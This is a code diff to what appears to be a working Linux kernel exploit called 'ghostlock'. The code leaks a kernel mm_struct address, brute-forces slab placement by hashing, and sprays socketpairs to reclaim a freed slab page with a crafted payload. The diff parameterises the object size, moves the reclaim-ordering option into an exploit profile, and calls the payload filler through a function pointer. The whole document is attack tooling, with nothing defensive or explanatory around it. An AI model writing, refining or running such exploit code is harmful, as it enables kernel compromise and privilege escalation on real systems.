@@ -42,6 +42,11 @@ static uint8_t *g_reclaim_payload;
 static unsigned g_reclaim_made;
 static int g_reclaim_lifo;
 
+static unsigned g_mm_obj_size = MM_OBJ_SIZE;
+
+static void fill_reclaim_payload(uint8_t *p, gl_word page_base);
+static void (*g_reclaim_fill)(uint8_t *p, gl_word page_base) = fill_reclaim_payload;
+
 struct ks_shared {
     volatile unsigned started, ready;
     unsigned piled, slow;
@@ -247,7 +252,7 @@ static inline uint32_t ks_hash(uintptr_t addr, gl_word mm, unsigned model, uint3
 
 static int ks_on_mm_grid(gl_word mm) {
     uint32_t slot = (uint32_t)(mm & (MM_SLAB_SIZE - 1));
-    return slot % MM_OBJ_SIZE == 0 && slot / MM_OBJ_SIZE < MM_OBJS;
+    return slot % g_mm_obj_size == 0 && slot / g_mm_obj_size < MM_OBJS;
 }
 
 static uint64_t ks_mm_total_span(void) {
@@ -317,7 +322,7 @@ static void *ks_brute_thread(void *opaque) {
     if (x->grid_only) {
         for (gl_word base = x->start; base < x->end && !*x->found; base += MM_SLAB_SIZE) {
             for (unsigned slot = 0; slot < MM_OBJS; slot++) {
-                gl_word mm = base + slot * MM_OBJ_SIZE;
+                gl_word mm = base + slot * g_mm_obj_size;
                 if (!ks_hits_agree(mm, x->model, x->hashsize, x->hits, x->tolerate))
                     continue;
                 x->candidates++;
@@ -436,9 +441,9 @@ static void ks_report_probe(void) {
 static void ks_report_candidate(gl_word mm) {
     for (unsigned shift = MM_SLAB_SHIFT; shift <= MM_SLAB_SHIFT + KS_SLAB_SHIFTS; shift++) {
         uint32_t within = (uint32_t)(mm & ((1u << shift) - 1u));
-        if (within % MM_OBJ_SIZE == 0)
+        if (within % g_mm_obj_size == 0)
             info("candidate %llx is slot %u of a %u byte slab", GL_A(mm),
-                 within / MM_OBJ_SIZE, 1u << shift);
+                 within / g_mm_obj_size, 1u << shift);
     }
     info("candidate %llx sits %u into a %u byte slab", GL_A(mm),
          (uint32_t)(mm & (MM_SLAB_SIZE - 1u)), MM_SLAB_SIZE);
@@ -608,7 +613,7 @@ static int setup_socket_reclaim(gl_word page_base) {
     g_reclaim_svs = calloc(RECLAIM_PAGES, sizeof(*g_reclaim_svs));
     if (!g_reclaim_payload || !g_reclaim_svs)
         return 0;
-    fill_reclaim_payload(g_reclaim_payload, page_base);
+    g_reclaim_fill(g_reclaim_payload, page_base);
 
     for (g_reclaim_made = 0; g_reclaim_made < RECLAIM_PAGES; g_reclaim_made++) {
         if (socketpair(AF_UNIX, SOCK_STREAM | SOCK_CLOEXEC, 0, g_reclaim_svs[g_reclaim_made]))
@@ -650,10 +655,7 @@ static int prepare_reclaimed_page(void) {
     int pre[MM_OBJS_MAX - 1], post[MM_OBJS_MAX];
     if (!prep || !spray)
         return 0;
-    {
-        const char *e = getenv("GHOSTLOCK_RECLAIM_LIFO");
-        g_reclaim_lifo = (e && *e && *e != '0' && MM_SLAB_SIZE <= 0x1000u);
-    }
+    g_reclaim_lifo = (g_profile.exploit.reclaim_lifo && MM_SLAB_SIZE <= 0x1000u);
     pin_core(CONSUMER_CORE);
     if (g_reclaim_lifo)
         info("shaping the mm_struct cache, single page slab lifo reclaim");
@@ -711,11 +713,11 @@ static int prepare_reclaimed_page(void) {
     gl_word page_base = leaked_mm & ~(gl_word)(MM_SLAB_SIZE - 1);
     if (!ks_on_mm_grid(leaked_mm)) {
         bad("mm sits %u into its %u byte slab, not a multiple of 0x%x, so the page base is unsafe",
-            (uint32_t)(leaked_mm - page_base), MM_SLAB_SIZE, MM_OBJ_SIZE);
+            (uint32_t)(leaked_mm - page_base), MM_SLAB_SIZE, g_mm_obj_size);
         return 0;
     }
     info("mm is slot %u of %u in its %u byte slab",
-         (uint32_t)((leaked_mm - page_base) / MM_OBJ_SIZE), MM_OBJS, MM_SLAB_SIZE);
+         (uint32_t)((leaked_mm - page_base) / g_mm_obj_size), MM_OBJS, MM_SLAB_SIZE);
     pin_core(CONSUMER_CORE);
     if (!setup_socket_reclaim(page_base))
         return 0;
